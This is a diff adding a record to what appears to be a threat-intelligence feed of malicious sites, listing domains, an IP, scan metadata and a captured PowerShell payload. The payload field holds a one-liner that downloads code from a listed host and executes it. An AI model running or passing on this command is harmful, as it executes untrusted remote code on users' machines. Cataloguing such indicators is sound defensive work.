@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "appraisalservicesaz.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/374a44f4f81119c8"
+    ],
+    "IP": [
+      "162.159.134.42"
+    ],
+    "Related": [],
+    "Payload": "irm 'codes-veri.beer/374a44f4f81119c8'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/374a44f4f81119c8"
+    ],
+    "ReportId": "cmx3pcats04hi0omlx7tbjnew",
+    "ScannedAt": "2026-11-30T20:09:49.806000+00:00"
+  },
+  {
     "UrlDomain": "nkbplaytech.com",
     "DeliveryUrl": [
       "casains.net",
